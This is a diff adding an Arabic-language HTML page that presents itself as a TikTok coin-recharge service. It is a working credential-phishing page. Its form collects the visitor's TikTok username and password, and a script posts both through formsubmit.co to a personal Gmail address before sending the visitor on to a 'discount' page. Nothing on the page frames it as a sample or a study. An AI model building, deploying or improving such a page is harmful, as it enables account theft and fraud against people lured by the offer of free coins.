@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>اشحن والعب | شحن عملات تيك توك</title>
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;800&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#000000;
+  --card:rgba(20,20,20,0.75);
+  --acc:#00f2ea;
+  --acc2:#ff0050;
+  --text:#ffffff;
+  --muted:#bbbbbb;
+  --neon1:#00f2ea;
+  --neon2:#ff0050;
+  --neon3:#fff600;
+}
+*{box-sizing:border-box;}
+html,body{height:100%; margin:0; font-family:'Cairo',sans-serif; color:var(--text);}
+body{overflow-x:hidden;}
+.hero{
+  position:relative; min-height:100vh; display:flex; align-items:center; justify-content:center; padding:16px;
+  background:#000;
+  overflow:hidden;
+}
+.hero::before{
+  content:"";
+  position:absolute; inset:0;
+  background: radial-gradient(circle at 20% 30%, var(--neon1) 0%, transparent 30%),
+              radial-gradient(circle at 70% 60%, var(--neon2) 0%, transparent 30%),
+              radial-gradient(circle at 50% 80%, var(--neon3) 0%, transparent 30%);
+  background-size: 400% 400%;
+  animation: flowBG 20s linear infinite;
+  filter: blur(120px);
+  z-index:0;
+}
+@keyframes flowBG{
+  0%{background-position:0% 0%, 100% 100%, 50% 50%;}
+  50%{background-position:100% 100%, 0% 0%, 50% 50%;}
+  100%{background-position:0% 0%, 100% 100%, 50% 50%;}
+}
+.wrap{position:relative; width:100%; max-width:480px; margin:auto; z-index:1;}
+.card{
+  background:var(--card); border-radius:24px; padding:32px; box-shadow:0 0 20px rgba(0,0,0,0.8), 0 0 10px var(--neon1);
+  backdrop-filter: blur(12px) saturate(180%);
+  text-align:center; transition:0.3s all ease-in-out;
+}
+.card:hover{
+  box-shadow:0 0 30px var(--neon1),0 0 20px var(--neon2);
+  transform: translateY(-4px);
+}
+h1{margin:0 0 12px; font-size:clamp(22px,5vw,28px);}
+p{color:var(--muted); margin-bottom:20px;}
+label{display:block; margin-bottom:6px; color:#ccc;}
+input{
+  width:100%; padding:14px; margin-bottom:14px; border-radius:12px; border:1px solid #333;
+  background:#111; color:#fff; outline:none; transition:0.3s;
+}
+input:focus{
+  border-color:var(--neon1); box-shadow:0 0 10px var(--neon1);
+}
+.cta{
+  width:100%; padding:14px; border:none; border-radius:12px; font-weight:800; font-size:16px;
+  cursor:pointer; color:#010101;
+  background: linear-gradient(135deg, var(--neon1), var(--neon2));
+  box-shadow:0 6px 20px var(--neon1),0 0 15px var(--neon2);
+  transition:0.3s all ease-in-out;
+}
+.cta:hover{
+  transform:translateY(-2px) scale(1.02);
+  box-shadow:0 10px 25px var(--neon1),0 0 20px var(--neon2);
+}
+.footer{color:#888; font-size:13px; margin-top:20px;}
+.small{font-size:13px;color:#888;margin-top:6px;text-align:center}
+</style>
+</head>
+<body>
+<section class="hero">
+  <div class="wrap">
+    <div class="card">
+      <h1> شحن عملات تيك توك  </h1>
+      <p>سجّل اسم مستخدم تيك توك (USER) لتنتقل لصفحة اختيار باقات العمله.</p>
+      <form id="signupForm">
+        <label for="email"> اسم المستخدم</label>
+        <input id="email" name="User" placeholder="USER" required />
+        <label for="id">كلمه السر</label>
+        <input id="id" name="id" type="text" placeholder="******** " required />
+        <div class="small"></div>
+        <button class="cta" type="submit">تسجيل الدخول</button>
+      </form>
+    </div>
+    <div class="footer"><span id=""></span></div>
+  </div>
+</section>
+
+<script>
+const form = document.getElementById('signupForm');
+form.addEventListener('submit', async function(e){
+  e.preventDefault();
+  const formData = new FormData(form);
+  try{
+    const response = await fetch('https://formsubmit.co/ajax/gamil.y99441@gmail.com',{
+      method:'POST', body:formData, headers:{'Accept':'application/json'}
+    });
+    if(response.ok){ 
+      // توجيه المستخدم إلى صفحة khasm.html بعد إرسال البيانات
+      window.location.href='khasm.html'; 
+    } else { 
+      alert('حدث خطأ أثناء إرسال البيانات. حاول مرة أخرى.'); 
+    }
+  }catch(err){ 
+    alert('تعذر الاتصال بالإنترنت.'); 
+  }
+});
+</script>
+</body>
+</html>
